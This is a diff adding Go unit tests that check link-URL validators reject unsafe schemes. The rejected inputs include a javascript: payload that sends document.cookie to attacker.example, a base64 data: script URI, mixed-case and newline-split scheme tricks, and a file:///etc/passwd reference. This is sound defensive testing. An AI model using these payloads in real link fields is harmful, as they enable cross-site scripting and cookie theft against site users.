@@ -240,3 +240,161 @@ func TestValidateArtifactURI(t *testing.T) {
 		})
 	}
 }
+
+func TestValidateLinkURI(t *testing.T) {
+	tests := []struct {
+		name        string
+		uri         string
+		expectError bool
+		errContains string
+	}{
+		{
+			name: "valid https URL",
+			uri:  "https://www.apache.org/licenses/LICENSE-2.0",
+		},
+		{
+			name: "valid http URL",
+			uri:  "http://example.com/LICENSE",
+		},
+		{
+			name:        "javascript scheme",
+			uri:         "javascript:fetch('https://attacker.example/'+document.cookie)",
+			expectError: true,
+			errContains: `unsupported scheme "javascript"`,
+		},
+		{
+			name:        "uppercase javascript scheme",
+			uri:         "JaVaScRiPt:alert(1)",
+			expectError: true,
+			errContains: `unsupported scheme "javascript"`,
+		},
+		{
+			name:        "data scheme",
+			uri:         "data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg==",
+			expectError: true,
+			errContains: `unsupported scheme "data"`,
+		},
+		{
+			name:        "scheme with an embedded newline",
+			uri:         "java\nscript:alert(1)",
+			expectError: true,
+			errContains: "invalid link URL",
+		},
+		{
+			name:        "file scheme",
+			uri:         "file:///etc/passwd",
+			expectError: true,
+			errContains: `unsupported scheme "file"`,
+		},
+		{
+			name:        "scheme relative URL",
+			uri:         "//attacker.example/LICENSE",
+			expectError: true,
+			errContains: `unsupported scheme ""`,
+		},
+		{
+			name:        "no scheme",
+			uri:         "www.example.com/LICENSE",
+			expectError: true,
+			errContains: `unsupported scheme ""`,
+		},
+		{
+			name:        "empty URL",
+			uri:         "",
+			expectError: true,
+			errContains: "cannot be empty",
+		},
+	}
+
+	for _, tt := range tests {
+		t.Run(tt.name, func(t *testing.T) {
+			err := ValidateLinkURI(tt.uri)
+			if tt.expectError {
+				require.Error(t, err)
+				assert.Contains(t, err.Error(), tt.errContains)
+			} else {
+				require.NoError(t, err)
+			}
+		})
+	}
+}
+
+func TestValidateLinkURIOrReference(t *testing.T) {
+	tests := []struct {
+		name        string
+		uri         string
+		expectError bool
+		errContains string
+	}{
+		{
+			name: "bare org/repo reference",
+			uri:  "google/mcp",
+		},
+		{
+			name: "host-qualified reference",
+			uri:  "github.com/google/mcp",
+		},
+		{
+			name: "valid https URL",
+			uri:  "https://github.com/google/mcp",
+		},
+		{
+			name: "valid http URL",
+			uri:  "http://example.com/src",
+		},
+		{
+			name:        "javascript scheme",
+			uri:         "javascript:fetch('https://attacker.example/'+document.cookie)",
+			expectError: true,
+			errContains: `unsupported scheme "javascript"`,
+		},
+		{
+			name:        "uppercase javascript scheme",
+			uri:         "JaVaScRiPt:alert(1)",
+			expectError: true,
+			errContains: `unsupported scheme "javascript"`,
+		},
+		{
+			name:        "data scheme",
+			uri:         "data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg==",
+			expectError: true,
+			errContains: `unsupported scheme "data"`,
+		},
+		{
+			name:        "scheme with an embedded newline",
+			uri:         "java\nscript:alert(1)",
+			expectError: true,
+			errContains: "invalid link URL",
+		},
+		{
+			name:        "file scheme",
+			uri:         "file:///etc/passwd",
+			expectError: true,
+			errContains: `unsupported scheme "file"`,
+		},
+		{
+			name:        "scheme relative URL",
+			uri:         "//attacker.example/src",
+			expectError: true,
+			errContains: "must have an http or https scheme",
+		},
+		{
+			name:        "empty URL",
+			uri:         "",
+			expectError: true,
+			errContains: "cannot be empty",
+		},
+	}
+
+	for _, tt := range tests {
+		t.Run(tt.name, func(t *testing.T) {
+			err := ValidateLinkURIOrReference(tt.uri)
+			if tt.expectError {
+				require.Error(t, err)
+				assert.Contains(t, err.Error(), tt.errContains)
+			} else {
+				require.NoError(t, err)
+			}
+		})
+	}
+}
